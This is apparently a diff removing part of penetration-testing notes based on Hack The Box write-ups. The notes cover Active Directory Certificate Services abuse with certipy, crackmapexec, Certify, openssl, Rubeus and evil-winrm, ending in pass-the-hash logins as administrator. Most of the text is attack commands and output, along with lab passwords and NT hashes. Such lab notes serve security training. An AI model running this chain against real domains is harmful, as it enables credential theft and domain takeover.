-6. With this certificate as the administrator user, the easiest way to get a shell is to use it to get the NTLM hash for the user with the auth command
-```
-certipy auth -pfx administrator.pfx -dc-ip manager.htb
-```
-7. I’ll use ntpdate to sync my VM’s time to Manager’s:
-```
-sudo ntpdate 10.10.11.236
-```
-8. Now it works, leaking the hash:
-```
-oxdf@hacky$ certipy auth -pfx administrator.pfx -dc-ip 10.10.11.236                                   
-Certipy v4.8.2 - by Oliver Lyak (ly4k)
-
-[*] Using principal: administrator@manager.htb
-[*] Trying to get TGT...
-[*] Got TGT
-[*] Saved credential cache to 'administrator.ccache'
-[*] Trying to retrieve NT hash for 'administrator'
-[*] Got hash for 'administrator@manager.htb': aad3b435b51404eeaad3b435b51404ee:ae5064c2f62317332c88629e025924ef
-```
-With the hash, I can get a shell as administrator using Evil-WinRM:
-
-**Attack Scenario 1 ESC9**
-
-[More](https://0xdf.gitlab.io/2025/03/15/htb-certified.html#esc9-background)
-
-
-**Certify**
-```
-0. Identify is cetificate issuer is AD 
-1. Identify ADCS 
-2. Identify Vulnerable Template
-3. Abuse Template
-4. Check for scenario in Certify Github Readme and exploit and get the NTLM hash
-```
-0. Identify is cetificate issuer is AD 
-
-```
-# It’s interesting to note the certificate authority that issued the certificate is sequel-DC-CA.
-
-
-oxdf@hacky$ openssl s_client -showcerts -connect 10.10.11.202:3269  | openssl x509 -noout -text
-...[snip]...                                                
-Certificate:                                                     
-    Data:                                                        
-        Version: 3 (0x2)                                         
-        Serial Number:   
-            1e:00:00:00:04:90:52:7b:fc:91:38:74:2f:00:00:00:00:00:04 
-        Signature Algorithm: sha256WithRSAEncryption
-        Issuer: DC = htb, DC = sequel, CN = sequel-DC-CA
-        Validity                                  
-            Not Before: Nov 18 21:20:35 2022 GMT
-            Not After : Nov 18 21:20:35 2023 GMT
-        Subject: CN = dc.sequel.htb   
-        Subject Public Key Info:                   
-            Public Key Algorithm: rsaEncryption
-...[snip]...
-```
-
-1. Identify ADCS 
-
-Another quick way to check for this is using crackmapexec
-```
-# It finds the same CN: sequel-DC-CA that I noticed above.
-
-oxdf@hacky$ crackmapexec ldap 10.10.11.202 -u ryan.cooper -p NuclearMosquito3 -M adcs
-SMB         10.10.11.202    445    DC               [*] Windows 10.0 Build 17763 x64 (name:DC) (domain:sequel.htb) (signing:True) (SMBv1:False)
-LDAPS       10.10.11.202    636    DC               [+] sequel.htb\ryan.cooper:NuclearMosquito3 
-ADCS                                                Found PKI Enrollment Server: dc.sequel.htb
-ADCS                                                Found CN: sequel-DC-CA
-```
-
-2. Identify Vulnerable Template
-
-For this we will use a tool called `Certify` (Certify is a C# tool to enumerate and abuse misconfigurations in Active Directory Certificate Services (AD CS).)
-
-Download Certify from SharpCollection [here](https://github.com/Flangvik/SharpCollection/tree/master/NetFramework_4.7_Any) and upload it to target.
-```
-*Evil-WinRM* PS C:\tmp> upload certify.exe
-```
-As per Certify [ReadMe](https://github.com/GhostPack/Certify) 
-
-By default, this looks across standard low privilege groups. I like to add /currentuser to instead look across the groups for the current user, but both are valuable depending on the scenario.
-```
-*Evil-WinRM* PS C:\tmp> .\Certify.exe find /vulnerable /currentuser
-```
-This gives us vulnerable certificate.
-```
-[!] Vulnerable Certificates Templates :
-
-    CA Name                               : dc.sequel.htb\sequel-DC-CA
-    Template Name                         : UserAuthentication
-    Schema Version                        : 2
-    Validity Period                       : 10 years
-    Renewal Period                        : 6 weeks
-    msPKI-Certificate-Name-Flag          : ENROLLEE_SUPPLIES_SUBJECT
-    mspki-enrollment-flag                 : INCLUDE_SYMMETRIC_ALGORITHMS, PUBLISH_TO_DS
-    Authorized Signatures Required        : 0
-    pkiextendedkeyusage                   : Client Authentication, Encrypting File System, Secure Email
-    mspki-certificate-application-policy  : Client Authentication, Encrypting File System, Secure Email
-    Permissions
-      Enrollment Permissions
-        Enrollment Rights           : sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
-                                      sequel\Domain Users           S-1-5-21-4078382237-1492182817-2568127209-513
-                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
-      Object Control Permissions
-        Owner                       : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
-        WriteOwner Principals       : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
-                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
-                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
-        WriteDacl Principals        : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
-                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
-                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
-        WriteProperty Principals    : sequel\Administrator          S-1-5-21-4078382237-1492182817-2568127209-500
-                                      sequel\Domain Admins          S-1-5-21-4078382237-1492182817-2568127209-512
-                                      sequel\Enterprise Admins      S-1-5-21-4078382237-1492182817-2568127209-519
-
-
-
-Certify completed in 00:00:10.6704482
-
-```
-
-3. Abuse Template
-
-we can have multiple scenerio as per Certify [ReadMe](https://github.com/GhostPack/Certify) 
-
-In above case The danger is that sequel\Domain Users has Enrollment Rights for the certificate (this is scenario 3 in the Certify README).
-
-1. Request a certificate with an alternative name of administrator. It returns a cert.pem
-```
-*Evil-WinRM* PS C:\tmp> .\Certify.exe request /ca:dc.sequel.htb\sequel-DC-CA /template:UserAuthentication /altname:administrator
-```
-
-2. Copy everything from -----BEGIN RSA PRIVATE KEY----- to -----END CERTIFICATE----- into a file cert.pem on our host and convert it to a .pfx using the command given, entering no password when prompted:
-```
-openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx
-```
-
-3. Upload cert.pfx, as well as a copy of Rubeus downloaded from [SharpCollection](https://github.com/GhostPack/Rubeus) [download](https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/blob/master/Rubeus.exe), and then run the asktgt command, passing it the certificate to get a TGT as administrator
-
-```
-*Evil-WinRM* PS C:\tmp> upload cert.pfx
-*Evil-WinRM* PS C:\tmp> upload Rubeus.exe
-```
-```
-*Evil-WinRM* PS C:\tmp> .\Rubeus.exe asktgt /user:administrator /certificate:C:\tmp\cert.pfx /getcredentials /show /nowrap
-```
-
-4. We got the NTLM hash in last, now we can simply winrm using this
-
-```
-evil-winrm -i 10.10.11.202 -u administrator -H A52F78E4C751E5F5E17E1E9F3E58F4EE
-```
 
 ### Runas
 
